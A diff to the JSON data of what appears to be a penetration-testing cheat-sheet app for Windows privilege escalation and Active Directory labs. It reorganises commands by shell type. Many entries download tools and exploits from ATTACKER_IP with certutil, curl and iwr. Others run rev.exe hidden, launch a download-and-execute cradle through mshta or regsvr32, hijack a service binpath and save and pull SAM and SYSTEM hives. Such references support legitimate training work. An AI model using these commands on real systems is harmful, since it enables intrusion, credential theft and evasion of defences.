@@ -15683,15 +15683,38 @@
     "cmd": "certutil -urlcache -f http://<KALI_IP>:8081/winPEASx64.exe C:\\Users\\Public\\wp.exe",
     "explanation": "winPEAS from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "ON THE BOX",
-    "route": "evil-winrm / rev shell"
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ]
+   },
+   {
+    "section": "ON THE BOX",
+    "cmd": "curl http://<KALI_IP>:8081/winPEASx64.exe -o C:\\Users\\Public\\wp.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
+    "route": [
+     "cmd (rev shell)"
+    ]
    },
    {
     "cmd": "powershell -c \"iwr http://<KALI_IP>:8081/winPEASx64.exe -OutFile C:\\Users\\Public\\wp.exe\"",
-    "explanation": "The PowerShell form - runs from cmd and from evil-winrm",
+    "explanation": "The PowerShell form",
     "section": "ON THE BOX",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)"
+    ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "section": "ON THE BOX",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file",
+    "cmd": "iwr http://<KALI_IP>:8081/winPEASx64.exe -OutFile C:\\Users\\Public\\wp.exe",
+    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "cmd /c \"if exist C:\\Users\\Public\\wp.exe (echo OK) else (echo MISSING)\"",
@@ -15810,7 +15833,12 @@
    }
   ],
   "pickerLabel": "I am on the box via",
-  "pickerAll": "show all"
+  "pickerAll": "show all",
+  "routeOrder": [
+   "cmd (rev shell)",
+   "PowerShell (evil-winrm)",
+   "RDP"
+  ]
  },
  {
   "id": "v3-sa-41",
@@ -15970,11 +15998,16 @@
     "section": "CHECK"
    },
    {
-    "cmd": "whoami /groups",
-    "explanation": "No SeImpersonate: check the groups instead - Backup Operators, DnsAdmins, Server Operators have their own card",
-    "section": "CHECK",
-    "fallback": true,
-    "useWhen": "no SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege"
+    "cmd": "",
+    "step": true,
+    "explanation": "No SeImpersonate: check your groups instead - Backup Operators, DnsAdmins, Server Operators have their own card",
+    "links": [
+     [
+      "v3-sa-42b",
+      "Privileged group abuse"
+     ]
+    ],
+    "section": "CHECK"
    },
    {
     "cmd": "sc.exe query spooler",
@@ -16555,8 +16588,15 @@
     "explanation": "If you are in Backup Operators, confirm the membership"
    },
    {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
-    "explanation": "Backup Operators can back up any file: dump the SAM and SYSTEM hives"
+    "cmd": "",
+    "step": true,
+    "explanation": "Backup Operators hold SeBackupPrivilege: save the SAM and SYSTEM hives and dump them on Kali",
+    "links": [
+     [
+      "v3-wpe-1",
+      "SeBackupPrivilege exploitation"
+     ]
+    ]
    }
   ],
   "links": [
@@ -16624,24 +16664,15 @@
   "description": "Automated enumeration for Windows. WinPEAS is the most comprehensive. Transfer it and run. Focus on colored/highlighted findings.",
   "commands": [
    {
-    "cmd": "whoami /all",
-    "explanation": "Instant situational awareness before you transfer anything, one command per line so it runs in cmd and in evil-winrm alike. Privileges and groups - SeImpersonate here goes straight to Potatoes",
-    "section": "FIRST LOOK"
-   },
-   {
-    "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\"",
-    "explanation": "OS and build",
-    "section": "FIRST LOOK"
-   },
-   {
-    "cmd": "netstat -ano | findstr LISTENING",
-    "explanation": "Listening ports, including localhost-only services the scan never saw",
-    "section": "FIRST LOOK"
-   },
-   {
-    "cmd": "sc.exe query state= all | findstr /i \"SERVICE_NAME\"",
-    "explanation": "Every service name - sc.exe, because in PowerShell bare sc is Set-Content",
-    "section": "FIRST LOOK"
+    "cmd": "",
+    "step": true,
+    "explanation": "Situational awareness first (Task 1). Come here once you know you're low-priv and need to enumerate.",
+    "links": [
+     [
+      "v3-wpe-0",
+      "Windows situational awareness"
+     ]
+    ]
    }
   ],
   "links": [
@@ -16719,11 +16750,6 @@
    }
   ],
   "alternatives": [
-   {
-    "cmd": "schtasks /query /fo LIST | findstr \"TaskName\"",
-    "explanation": "Scheduled task names",
-    "section": "FIRST LOOK"
-   },
    {
     "cmd": "",
     "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
@@ -16885,8 +16911,8 @@
     "section": "READ"
    },
    {
-    "cmd": "download C:\\Windows\\Temp\\wp.txt wp.txt",
-    "explanation": "Inside evil-winrm: pull the capture back to Kali. From a plain shell use the nc or smbserver route on the File Transfers card",
+    "cmd": "download C:/Windows/Temp/wp.txt wp.txt",
+    "explanation": "Inside evil-winrm: pull the capture back to Kali - forward slashes (evil-winrm strips backslashes). Saves to the folder you launched evil-winrm from. From a plain shell use the nc or smbserver route on the File Transfers card",
     "section": "READ",
     "route": [
      "PowerShell (evil-winrm)"
@@ -16901,9 +16927,15 @@
     "explanation": "RDP: the capture lands in ~/evil on Kali through the shared drive"
    },
    {
-    "cmd": "peasread wp.txt",
-    "explanation": "Peasread 2.0 on the capture: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services, DLL hijack folders, PowerShell history and stored credentials first, each with the next command. It reads PowerShell and cmd captures that the PEASS-ng parsers crash on",
-    "env": "kali",
+    "cmd": "",
+    "step": true,
+    "explanation": "Read the capture with peasread and route each finding to its card",
+    "links": [
+     [
+      "v4-wpe-read",
+      "Reading winPEAS / PowerUp / Seatbelt"
+     ]
+    ],
     "section": "READ"
    },
    {
@@ -17040,9 +17072,15 @@
     "explanation": "On the target: internal listeners, scheduled tasks and installed software from the raw capture"
    },
    {
-    "cmd": "whoami /priv",
-    "explanation": "SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege -> Token & privilege abuse (Potatoes) / Potato variants. Confirm the Spooler is running before PrintSpoofer: Get-Service Spooler",
-    "env": "windows"
+    "cmd": "",
+    "step": true,
+    "explanation": "SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege -> whoami /priv, the Spooler check and the potato choice are on Token & privilege abuse",
+    "links": [
+     [
+      "v3-sa-39",
+      "Token & privilege abuse (Potatoes)"
+     ]
+    ]
    },
    {
     "cmd": "whoami /priv | findstr /i \"SeBackup SeRestore\"",
@@ -17342,15 +17380,38 @@
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/chisel.exe C:\\Windows\\Temp\\chisel.exe",
     "explanation": "chisel from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "TRANSFER",
-    "route": "evil-winrm / rev shell"
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ]
+   },
+   {
+    "section": "TRANSFER",
+    "cmd": "curl http://ATTACKER_IP:8081/chisel.exe -o C:\\Windows\\Temp\\chisel.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
+    "route": [
+     "cmd (rev shell)"
+    ]
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/chisel.exe -OutFile C:\\Windows\\Temp\\chisel.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)"
+    ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "section": "TRANSFER",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file",
+    "cmd": "iwr http://ATTACKER_IP:8081/chisel.exe -OutFile C:\\Windows\\Temp\\chisel.exe",
+    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\chisel.exe (echo OK) else (echo MISSING)\"",
@@ -17374,7 +17435,19 @@
     "explanation": "A range scan in pure .NET. Slow, but it needs no binary and no outbound connection of its own",
     "section": "FORWARD",
     "fallback": true,
-    "useWhen": "no binary allowed and you need a range - slow, but nothing to upload"
+    "useWhen": "no binary allowed and you need a range - slow, but nothing to upload",
+    "route": [
+     "cmd (rev shell)",
+     "RDP"
+    ]
+   },
+   {
+    "cmd": "1..1024 | % {echo ((New-Object Net.Sockets.TcpClient).Connect('<HOST>',$_)) \"open $_\"} 2>$null",
+    "explanation": "evil-winrm: the same scan natively. Wrapped in powershell -c \"...\" here, $_ would be expanded (to nothing) by your own session first",
+    "section": "FORWARD",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "netsh interface portproxy add v4tov4 listenport=8888 listenaddress=0.0.0.0 connectport=8888 connectaddress=127.0.0.1",
@@ -17397,7 +17470,12 @@
   ],
   "workflow": true,
   "pickerLabel": "I am on the box via",
-  "pickerAll": "show all"
+  "pickerAll": "show all",
+  "routeOrder": [
+   "cmd (rev shell)",
+   "PowerShell (evil-winrm)",
+   "RDP"
+  ]
  },
  {
   "id": "v3-sa-38",
@@ -17495,9 +17573,15 @@
     "explanation": "PowerUp finds both classes at once. Get-ModifiablePath misses paths that carry arguments, so confirm by hand"
    },
    {
-    "cmd": "wmic service get name,displayname,pathname,startmode | findstr /i \"auto\" | findstr /i /v \"c:\\windows\"",
-    "explanation": "wmic sweep for unquoted service paths that auto-start and sit outside C:\\Windows",
-    "note": "A hit is only exploitable with a writable directory on the path - see the dedicated unquoted-path card."
+    "cmd": "",
+    "step": true,
+    "explanation": "Unquoted service paths (auto-start, outside C:\\Windows): the wmic sweep and the exploit are on Unquoted service path",
+    "links": [
+     [
+      "v3-wpe-10",
+      "Unquoted service path"
+     ]
+    ]
    },
    {
     "cmd": "sc.exe config <ServiceName> binpath= \"C:\\Windows\\Temp\\rev.exe\"",
@@ -17790,12 +17874,15 @@
     "explanation": "Full verbose dump of every scheduled task when the filtered view hides something"
    },
    {
-    "cmd": "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
-    "explanation": "HKLM Run key - machine-wide autorun programs, covered in depth by the registry-autorun card"
-   },
-   {
-    "cmd": "reg query HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
-    "explanation": "HKCU Run key - current-user autorun programs"
+    "cmd": "",
+    "step": true,
+    "explanation": "Run keys (HKLM and HKCU autoruns): the queries and the binary swap are on Registry autorun",
+    "links": [
+     [
+      "v3-wpe-11",
+      "Registry autorun exploitation"
+     ]
+    ]
    }
   ],
   "seeAlso": null
@@ -18016,14 +18103,20 @@
     "explanation": "PowerShell fallback for the patch list when wmic is missing or denied",
     "section": "IDENTIFY",
     "fallback": true,
-    "useWhen": "wmic is missing or denied"
+    "useWhen": "wmic is missing or denied",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "Get-CimInstance -Class win32_quickfixengineering | Where-Object { $_.Description -eq \"Security Update\" }",
     "explanation": "Which patches are actually installed. Match the exploit to the build before running anything that can crash the box",
     "section": "IDENTIFY",
     "fallback": true,
-    "useWhen": "wmic and Get-HotFix are denied - query the WMI class directly"
+    "useWhen": "wmic and Get-HotFix are denied - query the WMI class directly",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    }
   ],
   "links": [
@@ -18094,11 +18187,34 @@
   ],
   "alternatives": [
    {
-    "cmd": "systeminfo",
-    "explanation": "Full systeminfo dump when you need the complete hotfix list and environment",
+    "cmd": "powershell -c \"Get-HotFix | Sort-Object InstalledOn\"",
+    "explanation": "cmd / RDP: the patch list through powershell -c when wmic is missing (Get-HotFix is a PowerShell cmdlet)",
     "section": "IDENTIFY",
-    "fallback": true,
-    "useWhen": "you need the full hotfix list saved for wesng on Kali"
+    "route": [
+     "cmd (rev shell)",
+     "RDP"
+    ]
+   },
+   {
+    "cmd": "powershell -c \"Get-CimInstance -Class win32_quickfixengineering | Where-Object { $_.Description -eq 'Security Update' }\"",
+    "explanation": "cmd / RDP: the installed security updates through powershell -c",
+    "section": "IDENTIFY",
+    "route": [
+     "cmd (rev shell)",
+     "RDP"
+    ]
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Full systeminfo with every hotfix is on Situational awareness - save its output as sysinfo.txt on Kali for wesng below",
+    "links": [
+     [
+      "v3-wpe-0",
+      "Windows situational awareness"
+     ]
+    ],
+    "section": "IDENTIFY"
    },
    {
     "cmd": "python3 wes.py sysinfo.txt -i \"Elevation of Privilege\" --exploits-only",
@@ -18148,15 +18264,38 @@
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/exploit.exe C:\\Windows\\Temp\\exploit.exe",
     "explanation": "The chosen exploit from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "TRANSFER",
-    "route": "evil-winrm / rev shell"
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ]
+   },
+   {
+    "section": "TRANSFER",
+    "cmd": "curl http://ATTACKER_IP:8081/exploit.exe -o C:\\Windows\\Temp\\exploit.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
+    "route": [
+     "cmd (rev shell)"
+    ]
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/exploit.exe -OutFile C:\\Windows\\Temp\\exploit.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)"
+    ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "section": "TRANSFER",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file",
+    "cmd": "iwr http://ATTACKER_IP:8081/exploit.exe -OutFile C:\\Windows\\Temp\\exploit.exe",
+    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\exploit.exe (echo OK) else (echo MISSING)\"",
@@ -18174,7 +18313,12 @@
   "seeAlso": null,
   "workflow": true,
   "pickerLabel": "I am on the box via",
-  "pickerAll": "show all"
+  "pickerAll": "show all",
+  "routeOrder": [
+   "cmd (rev shell)",
+   "PowerShell (evil-winrm)",
+   "RDP"
+  ]
  },
  {
   "id": "v3-sa-postwin-standalone",
@@ -18287,8 +18431,15 @@
     "useWhen": "Remmina is not set up"
    },
    {
-    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
-    "explanation": "proof.txt with whoami, hostname and the IP in one screenshot - before any dump, because a crashed LSASS or a revert takes the box with it",
+    "cmd": "",
+    "step": true,
+    "explanation": "proof.txt first, before any dump - one screenshot with whoami, hostname and the IP",
+    "links": [
+     [
+      "v8-sa-proof-win",
+      "Capture proof flags"
+     ]
+    ],
     "section": "PROOF"
    },
    {
@@ -18435,7 +18586,7 @@
     "fallback": true
    },
    {
-    "cmd": "download C:\\Windows\\Temp\\sam",
+    "cmd": "download C:/Windows/Temp/sam",
     "explanation": "evil-winrm built-in: pulls the file to the folder you started evil-winrm from. Run it again for C:\\Windows\\Temp\\sys and C:\\Windows\\Temp\\sec",
     "section": "DUMP",
     "route": "A shell on the box",
@@ -20188,7 +20339,7 @@
     "fallback": true
    },
    {
-    "cmd": "download C:\\Windows\\Temp\\sam",
+    "cmd": "download C:/Windows/Temp/sam",
     "explanation": "evil-winrm built-in: pulls the file to the folder you started evil-winrm from. Run it again for C:\\Windows\\Temp\\sys and C:\\Windows\\Temp\\sec",
     "section": "DUMP",
     "route": "A shell on the box",
@@ -21356,16 +21507,40 @@
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
     "explanation": "SharpHound from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "FROM KALI",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
     "fallback": true
+   },
+   {
+    "section": "FROM KALI",
+    "fallback": true,
+    "cmd": "curl http://ATTACKER_IP:8081/SharpHound.exe -o C:\\Windows\\Temp\\sh.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
+    "route": [
+     "cmd (rev shell)"
+    ]
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
     "explanation": "The PowerShell form",
     "section": "FROM KALI",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)"
+    ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file",
+    "cmd": "iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe",
+    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\sh.exe (echo OK) else (echo MISSING)\"",
@@ -21457,7 +21632,12 @@
   "seeAlso": null,
   "workflow": true,
   "pickerLabel": "I am on the box via",
-  "pickerAll": "show all"
+  "pickerAll": "show all",
+  "routeOrder": [
+   "cmd (rev shell)",
+   "PowerShell (evil-winrm)",
+   "RDP"
+  ]
  },
  {
   "id": "v4-ad-ref-bhqueries",
@@ -25252,15 +25432,38 @@
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
     "explanation": "nc.exe from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "TRANSFER",
-    "route": "evil-winrm / rev shell"
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ]
+   },
+   {
+    "section": "TRANSFER",
+    "cmd": "curl http://ATTACKER_IP:8081/nc.exe -o C:\\Windows\\Temp\\nc.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
+    "route": [
+     "cmd (rev shell)"
+    ]
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)"
+    ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "section": "TRANSFER",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file",
+    "cmd": "iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe",
+    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\nc.exe (echo OK) else (echo MISSING)\"",
@@ -25277,7 +25480,19 @@
     "explanation": "Run a payload already on disk without a console window appearing",
     "section": "RUN",
     "fallback": true,
-    "useWhen": "a payload is already on disk and you want no console window"
+    "useWhen": "a payload is already on disk and you want no console window",
+    "route": [
+     "cmd (rev shell)",
+     "RDP"
+    ]
+   },
+   {
+    "cmd": "Start-Process C:\\Windows\\Temp\\rev.exe -WindowStyle Hidden",
+    "explanation": "evil-winrm: the same, no window. start /b is cmd-only - in PowerShell start is Start-Process",
+    "section": "RUN",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "mshta vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP:8081/rev.ps1)\"\", 0:close\")",
@@ -25285,7 +25500,11 @@
     "note": "Still ends in PowerShell, so anything watching PowerShell still sees it. The quoting here is fragile — doubled quotes are required.",
     "section": "RUN",
     "fallback": true,
-    "useWhen": "nc.exe is caught on disk - mshta launches a PowerShell cradle instead"
+    "useWhen": "nc.exe is caught on disk - mshta launches a PowerShell cradle instead",
+    "route": [
+     "cmd (rev shell)",
+     "RDP"
+    ]
    },
    {
     "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP:8081/shell.sct scrobj.dll",
@@ -25300,14 +25519,21 @@
     "fallback": true,
     "useWhen": "you need rev.exe started hidden from a VBScript",
     "cmd": "echo Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0 > C:\\Windows\\Temp\\run.vbs",
-    "explanation": "cmd: write a one-line VBScript that starts rev.exe with no window"
+    "explanation": "cmd: write a one-line VBScript that starts rev.exe with no window",
+    "route": [
+     "cmd (rev shell)",
+     "RDP"
+    ]
    },
    {
     "section": "RUN",
     "fallback": true,
     "useWhen": "you are in evil-winrm (PowerShell)",
     "cmd": "Set-Content C:\\Windows\\Temp\\run.vbs 'Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0'",
-    "explanation": "evil-winrm / PowerShell: the same file - echo there writes each word on its own line"
+    "explanation": "evil-winrm / PowerShell: the same file - echo there writes each word on its own line",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "section": "RUN",
@@ -25320,7 +25546,12 @@
   "seeAlso": null,
   "workflow": true,
   "pickerLabel": "I am on the box via",
-  "pickerAll": "show all"
+  "pickerAll": "show all",
+  "routeOrder": [
+   "cmd (rev shell)",
+   "PowerShell (evil-winrm)",
+   "RDP"
+  ]
  },
  {
   "id": "v3-pivot-0",
@@ -28993,11 +29224,11 @@
   ],
   "alternatives": [
    {
-    "cmd": "upload winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
+    "cmd": "upload winPEASx64.exe C:/Windows/Temp/wp.exe",
     "explanation": "Inside the session: upload"
    },
    {
-    "cmd": "download C:\\Windows\\Temp\\sam.bak ./sam.bak",
+    "cmd": "download C:/Windows/Temp/sam.bak ./sam.bak",
     "explanation": "Inside the session: download"
    },
    {
